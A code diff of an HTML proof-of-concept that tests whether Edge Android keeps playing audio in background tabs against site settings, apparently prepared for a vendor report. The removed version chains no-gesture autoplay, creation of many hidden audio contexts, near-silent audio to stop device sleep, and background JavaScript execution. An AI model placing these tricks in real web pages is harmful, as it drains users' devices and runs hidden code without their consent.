@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC: Chained Background Audio Bypass — Elevated Severity</title>
+<title>PoC: Background Audio Policy Bypass — MSRC Research</title>
 <style>
   * { margin: 0; padding: 0; box-sizing: border-box; }
   body {
@@ -12,58 +12,47 @@
     display: flex; flex-direction: column; align-items: center;
     min-height: 100vh; padding: 1.5rem;
   }
-  .container { max-width: 720px; width: 100%; }
-  h1 { font-size: 1.2rem; margin-bottom: 0.3rem; color: #00d4ff; }
+  .container { max-width: 700px; width: 100%; }
+  h1 { font-size: 1.3rem; margin-bottom: 0.3rem; color: #00d4ff; }
   .meta { font-size: 0.8rem; color: #888; margin-bottom: 1rem; }
-  .chain-box {
+  .instructions {
     background: #16213e; border: 1px solid #0f3460; border-radius: 8px;
-    padding: 1rem; margin-bottom: 1rem; font-size: 0.82rem; line-height: 1.6;
+    padding: 1rem; margin-bottom: 1rem; font-size: 0.85rem; line-height: 1.5;
   }
-  .chain-box h3 { color: #ff9800; margin-bottom: 0.5rem; font-size: 0.95rem; }
-  .chain-box .arrow { color: #00d4ff; font-weight: bold; }
+  .instructions strong { color: #00d4ff; }
   .btn {
     background: #0f3460; color: #e0e0e0; border: 1px solid #00d4ff;
     padding: 12px 24px; border-radius: 6px; font-size: 1rem;
-    cursor: pointer; margin-bottom: 0.5rem; width: 100%;
+    cursor: pointer; margin-bottom: 1rem; width: 100%;
   }
   .btn:active { background: #00d4ff; color: #1a1a2e; }
   .log-box {
     background: #0d0d1a; border: 1px solid #333; border-radius: 8px;
     padding: 1rem; font-family: 'SF Mono', 'Consolas', monospace;
-    font-size: 0.72rem; min-height: 200px; max-height: 50vh;
-    overflow-y: auto; line-height: 1.6; margin-top: 1rem;
+    font-size: 0.75rem; min-height: 200px; max-height: 50vh;
+    overflow-y: auto; line-height: 1.6;
   }
-  .pass { color: #4caf50; }
-  .fail { color: #f44336; }
-  .info { color: #888; }
-  .warn { color: #ff9800; }
-  .crit { color: #e040fb; }
+  .log-box .pass { color: #4caf50; }
+  .log-box .fail { color: #f44336; }
+  .log-box .info { color: #888; }
+  .log-box .warn { color: #ff9800; }
+  .log-box .bg { color: #e040fb; }
 </style>
 </head>
 <body>
 <div class="container">
-  <h1>PoC: Chained Background Audio Bypass</h1>
-  <p class="meta">Attack Chain — Autoplay + Background Persistence + Resource Abuse</p>
+  <h1>PoC: Background Audio Policy Bypass</h1>
+  <p class="meta">Edge Android — "Pemutaran audio latar belakang" = OFF</p>
 
-  <div class="chain-box">
-    <h3>Attack Chain (Low → Medium → High)</h3>
-    <p>
-      <span class="arrow">Stage 1:</span> Autoplay bypass — audio starts without user gesture<br>
-      <span class="arrow">Stage 2:</span> Background persistence — audio survives tab switch / screen off<br>
-      <span class="arrow">Stage 3:</span> Multiple audio contexts — resource exhaustion in background<br>
-      <span class="arrow">Stage 4:</span> Wake lock via audio — prevents device sleep, drains battery<br>
-      <span class="arrow">Stage 5:</span> Background timer — setInterval keeps firing via audio callback<br>
-    </p>
-    <p style="margin-top:8px; color:#ff9800;">
-      <strong>Combined Impact:</strong> A webpage can silently play audio, persist in background,
-      prevent device sleep, drain battery, and maintain active JS execution —
-      all without user awareness or consent.
-    </p>
+  <div class="instructions">
+    <strong>Steps to reproduce:</strong><br>
+    1. Pastikan "Pemutaran audio latar belakang" = OFF di Settings &gt; Site permissions<br>
+    2. Tap tombol "Start Audio Tests" di bawah<br>
+    3. Pindah ke tab lain / home screen / matikan layar<br>
+    4. Kembali ke tab ini dan lihat log — apakah audio tetap jalan di background
   </div>
 
-  <button class="btn" id="startBtn">Start Chained Attack (with gesture)</button>
-  <button class="btn" id="autoBtn">Start WITHOUT Gesture (autoplay chain)</button>
-
+  <button class="btn" id="startBtn">Start Audio Tests</button>
   <div class="log-box" id="log"></div>
 </div>
 
@@ -72,7 +61,8 @@
   'use strict';
 
   var logEl = document.getElementById('log');
-  var findings = [];
+  var startBtn = document.getElementById('startBtn');
+  var bgLog = [];
 
   function log(msg, cls) {
     var ts = new Date().toISOString().substr(11, 12);
@@ -83,328 +73,285 @@
     logEl.scrollTop = logEl.scrollHeight;
   }
 
-  function finding(stage, msg) {
-    findings.push({ stage: stage, msg: msg, time: new Date().toISOString() });
-    log('FINDING [Stage ' + stage + ']: ' + msg, 'pass');
-  }
-
-  log('=== Chained Background Audio Bypass PoC ===');
+  log('=== Background Audio Policy Bypass PoC ===');
   log('User-Agent: ' + navigator.userAgent);
+  log('Tap "Start Audio Tests" to begin.');
   log('---');
 
-  var bgCtxList = [];
-  var bgTimerCounts = { hidden: 0, total: 0 };
-  var resourceCount = 0;
+  // -----------------------------------------------
+  // Track visibility changes
+  // -----------------------------------------------
+  var visibilityLog = [];
 
-  // =============================================
-  // Stage 1: Autoplay bypass (no gesture)
-  // =============================================
-  function stage1_autoplay() {
-    log('[Stage 1] Autoplay bypass — attempting audio without gesture...', 'warn');
-
-    return new Promise(function (resolve) {
-      try {
-        var ctx = new (window.AudioContext || window.webkitAudioContext)();
-
-        if (ctx.state === 'running') {
-          finding(1, 'AudioContext created in "running" state without gesture');
-          bgCtxList.push(ctx);
-          resolve(true);
-          return;
-        }
-
-        ctx.resume().then(function () {
-          if (ctx.state === 'running') {
-            finding(1, 'AudioContext.resume() succeeded without user gesture');
-            bgCtxList.push(ctx);
-            resolve(true);
-          } else {
-            log('  Stage 1: AudioContext state=' + ctx.state + ' after resume', 'fail');
-            resolve(false);
-          }
-        }).catch(function () {
-          log('  Stage 1: Autoplay blocked (expected with no gesture)', 'fail');
-          resolve(false);
-        });
-      } catch (e) {
-        log('  Stage 1 error: ' + e.message, 'fail');
-        resolve(false);
-      }
-    });
-  }
-
-  // =============================================
-  // Stage 2: Background audio persistence
-  // =============================================
-  function stage2_persistence(ctx) {
-    log('[Stage 2] Background persistence — monitoring audio state...', 'warn');
-
-    if (!ctx && bgCtxList.length > 0) ctx = bgCtxList[0];
-    if (!ctx) {
-      ctx = new (window.AudioContext || window.webkitAudioContext)();
-      bgCtxList.push(ctx);
-    }
-
-    var osc = ctx.createOscillator();
-    var gain = ctx.createGain();
-    gain.gain.value = 0.08;
-    osc.frequency.value = 440;
-    osc.connect(gain);
-    gain.connect(ctx.destination);
-    osc.start();
-
-    log('  Oscillator started (440Hz, low volume).', 'info');
-    log('  Switch tabs or lock screen now to test persistence.', 'warn');
-
-    var bgDetections = 0;
-    var checkCount = 0;
-
-    var monitor = setInterval(function () {
-      checkCount++;
-
-      if (document.hidden) {
-        if (ctx.state === 'running') {
-          bgDetections++;
-          if (bgDetections <= 5 || bgDetections % 10 === 0) {
-            finding(2, 'Audio persists in background (detection #' + bgDetections + ', ctx=' + ctx.state + ')');
-          }
-        } else {
-          log('  Background check #' + checkCount + ': ctx=' + ctx.state + ' (suspended)', 'fail');
-        }
-      }
-
-      if (checkCount >= 90) {
-        clearInterval(monitor);
-        log('  Stage 2 monitoring complete: ' + bgDetections + ' background detections', 'warn');
-      }
-    }, 2000);
-  }
-
-  // =============================================
-  // Stage 3: Resource exhaustion in background
-  // =============================================
-  function stage3_resources() {
-    log('[Stage 3] Resource exhaustion — creating audio contexts in background...', 'warn');
-
-    var ctxCreatedInBg = 0;
-
-    var interval = setInterval(function () {
-      if (!document.hidden) return;
-
-      try {
-        var ctx = new (window.AudioContext || window.webkitAudioContext)();
-        var osc = ctx.createOscillator();
-        var gain = ctx.createGain();
-        gain.gain.value = 0;
-        osc.connect(gain);
-        gain.connect(ctx.destination);
-        osc.start();
-        bgCtxList.push(ctx);
-        ctxCreatedInBg++;
-        resourceCount++;
-
-        if (ctxCreatedInBg <= 3 || ctxCreatedInBg % 10 === 0) {
-          finding(3, 'Created AudioContext #' + ctxCreatedInBg + ' while tab is HIDDEN (total contexts: ' + bgCtxList.length + ')');
-        }
-      } catch (e) {
-        log('  Stage 3: Context creation failed at #' + ctxCreatedInBg + ': ' + e.message, 'fail');
-        clearInterval(interval);
-      }
-
-      if (ctxCreatedInBg >= 50) {
-        clearInterval(interval);
-        log('  Stage 3 complete: ' + ctxCreatedInBg + ' contexts created in background', 'warn');
-      }
-    }, 500);
-  }
-
-  // =============================================
-  // Stage 4: Wake lock via continuous audio
-  // =============================================
-  function stage4_wakelock() {
-    log('[Stage 4] Wake lock — preventing device sleep via audio...', 'warn');
-
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      bgCtxList.push(ctx);
-
-      // Continuous near-silent audio to keep device awake
-      var bufSize = 4096;
-      var proc = ctx.createScriptProcessor(bufSize, 1, 1);
-      var keepAliveCount = 0;
-
-      proc.onaudioprocess = function (e) {
-        var out = e.outputBuffer.getChannelData(0);
-        // Near-silent — just enough to keep audio pipeline active
-        for (var i = 0; i < out.length; i++) {
-          out[i] = Math.random() * 0.001;
-        }
-
-        if (document.hidden) {
-          keepAliveCount++;
-          if (keepAliveCount === 1 || keepAliveCount % 50 === 0) {
-            finding(4, 'Audio callback active while hidden — device cannot sleep (callback #' + keepAliveCount + ')');
-          }
-        }
-      };
-
-      proc.connect(ctx.destination);
-      log('  ScriptProcessor connected — near-silent audio to prevent sleep.', 'info');
-    } catch (e) {
-      log('  Stage 4 error: ' + e.message, 'fail');
-    }
-  }
-
-  // =============================================
-  // Stage 5: Background timer via audio callback
-  // =============================================
-  function stage5_bgTimer() {
-    log('[Stage 5] Background JS execution — timer via audio callback...', 'warn');
-
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      bgCtxList.push(ctx);
-
-      var proc = ctx.createScriptProcessor(16384, 1, 1);
-      var lastSecond = -1;
-
-      proc.onaudioprocess = function (e) {
-        var out = e.outputBuffer.getChannelData(0);
-        for (var i = 0; i < out.length; i++) out[i] = 0;
-
-        bgTimerCounts.total++;
-
-        if (document.hidden) {
-          bgTimerCounts.hidden++;
-
-          var now = Math.floor(Date.now() / 1000);
-          if (now !== lastSecond) {
-            lastSecond = now;
-            if (bgTimerCounts.hidden <= 5 || bgTimerCounts.hidden % 20 === 0) {
-              finding(5, 'JS executing in background via audio callback (hidden count: ' + bgTimerCounts.hidden + ')');
-            }
-          }
-        }
-      };
-
-      proc.connect(ctx.destination);
-      log('  Background timer active — JS execution continues via audio pipeline.', 'info');
-    } catch (e) {
-      log('  Stage 5 error: ' + e.message, 'fail');
-    }
-  }
-
-  // =============================================
-  // Summary on return to foreground
-  // =============================================
   document.addEventListener('visibilitychange', function () {
-    if (document.hidden) {
-      log('--- TAB HIDDEN ---', 'warn');
-    } else {
-      log('--- TAB VISIBLE ---', 'warn');
+    var state = document.hidden ? 'HIDDEN (backgrounded)' : 'VISIBLE (foregrounded)';
+    var ts = new Date().toISOString().substr(11, 12);
+    visibilityLog.push({ time: ts, hidden: document.hidden });
+    log('Visibility: ' + state, 'warn');
+  });
 
-      if (findings.length > 0) {
-        log('', 'info');
-        log('========== CHAIN SUMMARY ==========', 'crit');
-        log('Total findings: ' + findings.length, 'crit');
-        log('Active AudioContexts: ' + bgCtxList.length, 'crit');
-        log('Background timer callbacks: ' + bgTimerCounts.hidden, 'crit');
-        log('Resources allocated in background: ' + resourceCount, 'crit');
-        log('', 'crit');
+  // -----------------------------------------------
+  // Test A: Web Audio API continuous tone in background
+  // -----------------------------------------------
+  function testWebAudioBackground() {
+    log('Test A: Web Audio API — continuous tone across background', 'info');
 
-        var stages = {};
-        findings.forEach(function (f) {
-          stages[f.stage] = (stages[f.stage] || 0) + 1;
-        });
-        Object.keys(stages).forEach(function (s) {
-          log('  Stage ' + s + ': ' + stages[s] + ' finding(s)', 'crit');
-        });
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      var osc = ctx.createOscillator();
+      var gain = ctx.createGain();
+      gain.gain.value = 0.12;
+      osc.frequency.value = 440;
+      osc.connect(gain);
+      gain.connect(ctx.destination);
+      osc.start();
 
-        log('', 'crit');
-        log('SEVERITY ASSESSMENT:', 'crit');
-        var maxStage = Math.max.apply(null, Object.keys(stages).map(Number));
-        if (maxStage >= 4) {
-          log('  HIGH — Full chain: autoplay + persistence + resource abuse + wake lock + bg execution', 'crit');
-        } else if (maxStage >= 2) {
-          log('  MEDIUM — Partial chain: autoplay + background persistence', 'crit');
-        } else {
-          log('  LOW — Autoplay bypass only', 'crit');
+      log('  Oscillator started (440Hz). Will check if it survives background.', 'info');
+
+      var checkCount = 0;
+      var checkInterval = setInterval(function () {
+        checkCount++;
+        var hidden = document.hidden;
+        var ctxState = ctx.state;
+
+        if (hidden && ctxState === 'running') {
+          log('  FINDING: AudioContext still "running" while tab is HIDDEN (check #' + checkCount + ')', 'pass');
+          bgLog.push({ test: 'WebAudio', check: checkCount, state: ctxState, hidden: true });
+        } else if (hidden && ctxState === 'suspended') {
+          log('  AudioContext suspended while hidden (check #' + checkCount + ')', 'fail');
+        } else if (!hidden) {
+          log('  Foreground check #' + checkCount + ': ctx=' + ctxState, 'info');
         }
-        log('====================================', 'crit');
+
+        if (checkCount >= 60) {
+          clearInterval(checkInterval);
+          osc.stop();
+          ctx.close();
+          log('  Test A complete. ' + bgLog.filter(function(e) { return e.test === 'WebAudio'; }).length + ' background-running detections.', 'warn');
+        }
+      }, 2000);
+
+    } catch (e) {
+      log('  Web Audio failed: ' + e.message, 'fail');
+    }
+  }
+
+  // -----------------------------------------------
+  // Test B: HTMLAudioElement looping in background
+  // -----------------------------------------------
+  function testAudioElementBackground() {
+    log('Test B: HTMLAudioElement — looping playback across background', 'info');
+
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      var sr = ctx.sampleRate;
+      var dur = 2;
+      var buf = ctx.createBuffer(1, sr * dur, sr);
+      var d = buf.getChannelData(0);
+      for (var i = 0; i < d.length; i++) {
+        d[i] = Math.sin(2 * Math.PI * 660 * i / sr) * 0.1;
       }
+
+      var blob = audioBufferToWav(buf);
+      var url = URL.createObjectURL(blob);
+      var audio = new Audio(url);
+      audio.loop = true;
+
+      audio.play().then(function () {
+        log('  HTMLAudioElement playing (660Hz loop).', 'info');
+      }).catch(function (e) {
+        log('  play() rejected: ' + e.message, 'fail');
+      });
+
+      var checkCount = 0;
+      var checkInterval = setInterval(function () {
+        checkCount++;
+        var hidden = document.hidden;
+
+        if (hidden && !audio.paused) {
+          log('  FINDING: Audio element still playing while HIDDEN (check #' + checkCount + ')', 'pass');
+          bgLog.push({ test: 'AudioElement', check: checkCount, paused: false, hidden: true });
+        } else if (hidden && audio.paused) {
+          log('  Audio paused while hidden (check #' + checkCount + ')', 'fail');
+        }
+
+        if (checkCount >= 60) {
+          clearInterval(checkInterval);
+          audio.pause();
+          URL.revokeObjectURL(url);
+          log('  Test B complete. ' + bgLog.filter(function(e) { return e.test === 'AudioElement'; }).length + ' background-playing detections.', 'warn');
+        }
+      }, 2000);
+
+    } catch (e) {
+      log('  Audio element test failed: ' + e.message, 'fail');
+    }
+  }
+
+  // -----------------------------------------------
+  // Test C: SpeechSynthesis in background
+  // -----------------------------------------------
+  function testSpeechBackground() {
+    log('Test C: SpeechSynthesis — speaking while backgrounded', 'info');
+
+    if (!('speechSynthesis' in window)) {
+      log('  SpeechSynthesis not available', 'fail');
+      return;
+    }
+
+    var speakCount = 0;
+    var maxSpeaks = 10;
+
+    function speakOnce() {
+      if (speakCount >= maxSpeaks) {
+        log('  Test C complete. Check log for background speak events.', 'warn');
+        return;
+      }
+
+      var u = new SpeechSynthesisUtterance('Background audio test number ' + (speakCount + 1));
+      u.lang = 'en-US';
+      u.volume = 0.3;
+
+      u.onstart = function () {
+        var hidden = document.hidden;
+        if (hidden) {
+          log('  FINDING: SpeechSynthesis spoke while tab is HIDDEN (#' + (speakCount + 1) + ')', 'pass');
+          bgLog.push({ test: 'Speech', count: speakCount + 1, hidden: true });
+        } else {
+          log('  Speech #' + (speakCount + 1) + ' started (foreground)', 'info');
+        }
+      };
+
+      u.onend = function () {
+        speakCount++;
+        setTimeout(speakOnce, 3000);
+      };
+
+      u.onerror = function (e) {
+        log('  Speech error: ' + e.error, 'fail');
+        speakCount++;
+        setTimeout(speakOnce, 3000);
+      };
+
+      window.speechSynthesis.speak(u);
+    }
+
+    speakOnce();
+  }
+
+  // -----------------------------------------------
+  // Test D: Web Audio via ScriptProcessor (legacy path)
+  // -----------------------------------------------
+  function testScriptProcessorBackground() {
+    log('Test D: ScriptProcessorNode — callback in background', 'info');
+
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      var proc = ctx.createScriptProcessor(4096, 1, 1);
+      var phase = 0;
+      var bgCallbacks = 0;
+
+      proc.onaudioprocess = function (e) {
+        var out = e.outputBuffer.getChannelData(0);
+        for (var i = 0; i < out.length; i++) {
+          out[i] = Math.sin(phase) * 0.08;
+          phase += 2 * Math.PI * 550 / ctx.sampleRate;
+        }
+
+        if (document.hidden) {
+          bgCallbacks++;
+          if (bgCallbacks % 20 === 1) {
+            log('  FINDING: ScriptProcessor callback fired while HIDDEN (count: ' + bgCallbacks + ')', 'pass');
+            bgLog.push({ test: 'ScriptProcessor', count: bgCallbacks, hidden: true });
+          }
+        }
+      };
+
+      proc.connect(ctx.destination);
+      log('  ScriptProcessor connected (550Hz). Monitoring callbacks in background.', 'info');
+
+      setTimeout(function () {
+        proc.disconnect();
+        ctx.close();
+        log('  Test D complete. ' + bgCallbacks + ' background callbacks detected.', 'warn');
+      }, 120000);
+
+    } catch (e) {
+      log('  ScriptProcessor test failed: ' + e.message, 'fail');
+    }
+  }
+
+  // -----------------------------------------------
+  // WAV encoder (minimal)
+  // -----------------------------------------------
+  function audioBufferToWav(buffer) {
+    var numChannels = 1;
+    var sampleRate = buffer.sampleRate;
+    var data = buffer.getChannelData(0);
+    var byteRate = sampleRate * numChannels * 2;
+    var blockAlign = numChannels * 2;
+    var dataSize = data.length * 2;
+    var bufSize = 44 + dataSize;
+    var ab = new ArrayBuffer(bufSize);
+    var view = new DataView(ab);
+
+    function writeStr(offset, str) {
+      for (var i = 0; i < str.length; i++) view.setUint8(offset + i, str.charCodeAt(i));
+    }
+    writeStr(0, 'RIFF');
+    view.setUint32(4, bufSize - 8, true);
+    writeStr(8, 'WAVE');
+    writeStr(12, 'fmt ');
+    view.setUint32(16, 16, true);
+    view.setUint16(20, 1, true);
+    view.setUint16(22, numChannels, true);
+    view.setUint32(24, sampleRate, true);
+    view.setUint32(28, byteRate, true);
+    view.setUint16(32, blockAlign, true);
+    view.setUint16(34, 16, true);
+    writeStr(36, 'data');
+    view.setUint32(40, dataSize, true);
+    for (var i = 0; i < data.length; i++) {
+      var s = Math.max(-1, Math.min(1, data[i]));
+      view.setInt16(44 + i * 2, s < 0 ? s * 0x8000 : s * 0x7FFF, true);
+    }
+    return new Blob([ab], { type: 'audio/wav' });
+  }
+
+  // -----------------------------------------------
+  // Summary report when user comes back
+  // -----------------------------------------------
+  document.addEventListener('visibilitychange', function () {
+    if (!document.hidden && bgLog.length > 0) {
+      log('---', 'warn');
+      log('SUMMARY: ' + bgLog.length + ' total background audio events detected', 'bg');
+      var tests = {};
+      bgLog.forEach(function (e) {
+        tests[e.test] = (tests[e.test] || 0) + 1;
+      });
+      Object.keys(tests).forEach(function (t) {
+        log('  ' + t + ': ' + tests[t] + ' events while hidden', 'bg');
+      });
+      log('Background audio policy was BYPASSED for the above APIs.', 'bg');
     }
   });
 
-  // =============================================
-  // Cleanup
-  // =============================================
-  function cleanup() {
-    bgCtxList.forEach(function (ctx) {
-      try { ctx.close(); } catch (e) {}
-    });
-    bgCtxList = [];
-    log('All audio contexts closed.', 'info');
-  }
+  // -----------------------------------------------
+  // Start button (requires user gesture for fair test)
+  // -----------------------------------------------
+  startBtn.addEventListener('click', function () {
+    startBtn.disabled = true;
+    startBtn.textContent = 'Tests Running — switch tabs or lock screen now';
 
-  window.addEventListener('beforeunload', cleanup);
-
-  // =============================================
-  // Button: Start with gesture
-  // =============================================
-  document.getElementById('startBtn').addEventListener('click', function () {
-    this.disabled = true;
-    this.textContent = 'Running — switch tabs or lock screen now';
-
-    log('User clicked Start. Launching chain with gesture context...', 'warn');
-    log('Switch tabs or lock screen within 5 seconds.', 'warn');
+    log('User tapped Start. Running all background audio tests...');
+    log('Switch to another tab or lock screen in the next 5 seconds.');
     log('---');
 
-    var ctx = new (window.AudioContext || window.webkitAudioContext)();
-    bgCtxList.push(ctx);
-
-    stage2_persistence(ctx);
-    setTimeout(stage3_resources, 1000);
-    setTimeout(stage4_wakelock, 2000);
-    setTimeout(stage5_bgTimer, 3000);
+    testWebAudioBackground();
+    setTimeout(testAudioElementBackground, 500);
+    setTimeout(testSpeechBackground, 1000);
+    setTimeout(testScriptProcessorBackground, 1500);
   });
-
-  // =============================================
-  // Button: Start WITHOUT gesture (autoplay chain)
-  // =============================================
-  document.getElementById('autoBtn').addEventListener('click', function () {
-    this.disabled = true;
-    this.textContent = 'Simulating no-gesture autoplay chain...';
-
-    log('Testing full chain WITHOUT gesture (autoplay)...', 'warn');
-    log('---');
-
-    stage1_autoplay().then(function (bypassed) {
-      if (bypassed) {
-        log('Autoplay succeeded — launching remaining chain...', 'pass');
-        stage2_persistence(null);
-        setTimeout(stage3_resources, 1000);
-        setTimeout(stage4_wakelock, 2000);
-        setTimeout(stage5_bgTimer, 3000);
-      } else {
-        log('Autoplay blocked — chain requires Stage 1 to proceed.', 'fail');
-        log('Use "Start with gesture" button to test Stages 2-5.', 'info');
-      }
-    });
-  });
-
-  // =============================================
-  // Auto-attempt (true no-gesture test)
-  // =============================================
-  setTimeout(function () {
-    log('Auto-attempt: testing Stage 1 (autoplay) on page load...', 'info');
-    stage1_autoplay().then(function (bypassed) {
-      if (bypassed) {
-        finding(1, 'CRITICAL — Full autoplay bypass on page load, no gesture required');
-      } else {
-        log('Auto-attempt: autoplay correctly blocked on page load.', 'info');
-      }
-    });
-  }, 500);
 
 })();
 </script>
